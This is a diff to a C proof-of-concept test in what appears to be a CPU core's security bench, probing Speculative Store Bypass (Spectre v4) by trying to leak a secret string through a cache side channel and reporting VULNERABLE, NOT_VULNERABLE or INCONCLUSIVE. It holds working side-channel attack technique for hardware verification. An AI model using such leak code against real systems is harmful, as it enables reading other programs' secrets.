@@ -2,13 +2,20 @@
  * spectre-v4: Speculative Store Bypass (SSB), multi-byte attempt.
  *
  * Variant 4 lets a younger load speculatively bypass an older store whose
- * address is not yet resolved, reading a stale value.  The core blocks ANY
- * younger load while an older store address is unresolved
- * (rapt_lsu_ioq.sv:508-535, !ioq_addr_ready; no nuke/replay), so it is
- * structurally immune on a single hart.  This PoC attempts to leak a secret
- * string through the stale value and confirms the immunity with a live
- * positive control: the younger load must wait for address resolution, so no
- * stale byte is ever observed.  (spec-store-bypass.c is the single-byte form.)
+ * address is not yet resolved, reading a stale value.  With the Store-Set
+ * memory dependence predictor enabled (rapt_lsu_store_set.sv,
+ * RAPT_LSU_MDP_ENTRIES > 0) a load whose PC is not marked dependent
+ * (ioq_mdp_wait = 0) does issue past an older unresolved store
+ * (ioq_spec_issued, rapt_ioq_disambig.sv).  When the store resolves to an
+ * overlapping address the load replays INSIDE the IOQ (spec_replay_done) with
+ * no pipeline flush and the MDP marks the PC dependent, so the ARCHITECTURAL
+ * value is always the correctly forwarded one: no stale byte survives to be
+ * leaked architecturally.  This PoC attempts to leak a secret string through
+ * the architectural stale value and confirms that none survives, with a live
+ * positive control proving the probe channel registers a forwarded value.
+ * The transient residue a speculative bypass can leave before the replay is
+ * probed separately by spec-store-bypass.c (the single-byte transient form).
+ * With MDP disabled the load is ordered behind the unresolved store outright.
  */
 #include "bench.h"
 
@@ -21,7 +28,10 @@
 
 static uint8_t target_line[SC_LINE_BYTES]
     __attribute__((aligned(SC_LINE_BYTES)));
-static uint8_t *ptr_slot[8] __attribute__((aligned(SC_LINE_BYTES)));
+/* volatile forces a real memory load of ptr_slot[0] so the store address is
+ * genuinely unresolved; otherwise the compiler folds p == q and the SSB window
+ * collapses to a tautology (see spec-store-bypass.c). */
+static uint8_t *volatile ptr_slot[8] __attribute__((aligned(SC_LINE_BYTES)));
 static uint8_t probe_array[SC_PROBE_ENTRIES * SC_PROBE_STRIDE]
     __attribute__((aligned(SC_PAGE_BYTES)));
 static const char secret_str[] = "The Magic Words are Squeamish Ossifrage.";
@@ -31,7 +41,7 @@ int main(void) {
     return 1;
   sc_geom_t g;
   sc_calibrate(&g);
-  if (sc_evict_selftest(&g) != 0) {
+  if (sc_evict_selftest_core(&g) != 0) {
     printf("SCRESULT spectre-v4 ERROR reason=evict\n");
     return 1;
   }
@@ -42,8 +52,12 @@ int main(void) {
   sc_fence();
   uint32_t R = SECURITY_ATTACK_ROUNDS;
 
-  /* Positive control: architectural forwarding of a known value registers. */
-  int pos_ok_cnt = 0;
+  /* Positive control: architectural forwarding of a known value registers.
+   * L1-only scoring isolates the freshly forwarded line from the L2 residue
+   * sc_evict_capacity leaves behind (LFSR replacement), so the argmax is the
+   * touched index rather than a persistently L2-resident artifact. */
+  sc_score_t pos;
+  sc_score_reset(&pos);
   for (uint32_t r = 0; r < R; r++) {
     sc_evict_capacity(&g);
     target_line[0] = 0x42;
@@ -54,13 +68,10 @@ int main(void) {
     volatile uint8_t t = probe_array[(uintptr_t)leaked * SC_PROBE_STRIDE];
     (void)t;
     sc_fence();
-    sc_score_t pos;
-    sc_score_reset(&pos);
-    sc_probe_array(probe_array, &g, &pos, 0xa11ce + r);
-    if (pos.hits[0x42] > 0)
-      pos_ok_cnt++;
+    sc_probe_array_pos_l1(probe_array, &g, &pos, 0xa11ce + r, 0x42);
+    pos.rounds++;
   }
-  int pos_ok = pos_ok_cnt >= (int)R / 2;
+  int pos_ok = sc_pos_ok(&pos, 0x42, R);
 
   /* Multi-byte SSB attempt: stale value would be the pre-store secret byte. */
   uint32_t stale_total = 0;
@@ -97,17 +108,18 @@ int main(void) {
   }
   int multibit_ok = pos_ok && matched >= (SECURITY_SECRET_LEN + 1) / 2;
   printf("SCRESULT spectre-v4 %s pos=%d stale_total=%u rounds=%u\n",
-         (stale_total > R / 4) ? "VULNERABLE" : "NOT_VULNERABLE", pos_ok,
-         (unsigned)stale_total, (unsigned)R);
+         !pos_ok ? "INCONCLUSIVE"
+                 : ((stale_total > R / 4) ? "VULNERABLE" : "NOT_VULNERABLE"),
+         pos_ok, (unsigned)stale_total, (unsigned)R);
   printf("SCRESULT spectre-v4-multibit %s pos=%d leaked=%d/%d rounds=%u\n",
-         multibit_ok ? "VULNERABLE" : "NOT_VULNERABLE", pos_ok, matched,
-         SECURITY_SECRET_LEN, (unsigned)R);
+         !pos_ok ? "INCONCLUSIVE" : (multibit_ok ? "VULNERABLE" : "NOT_VULNERABLE"),
+         pos_ok, matched, SECURITY_SECRET_LEN, (unsigned)R);
   if (stale_total > R / 4 || multibit_ok)
-    printf("[spectre-v4] VULNERABLE: speculative store bypass leak\n");
+    printf("[spectre-v4] VULNERABLE: architectural stale value leaked\n");
   else if (!pos_ok)
     printf("[spectre-v4] INCONCLUSIVE: positive control failed\n");
   else
-    printf("[spectre-v4] NOT VULNERABLE: younger load blocked behind "
-           "unresolved store (structural immunity, control live)\n");
+    printf("[spectre-v4] NOT VULNERABLE: no architectural stale byte survives "
+           "(IOQ replay corrects the bypassed load, control live)\n");
   return 0;
 }
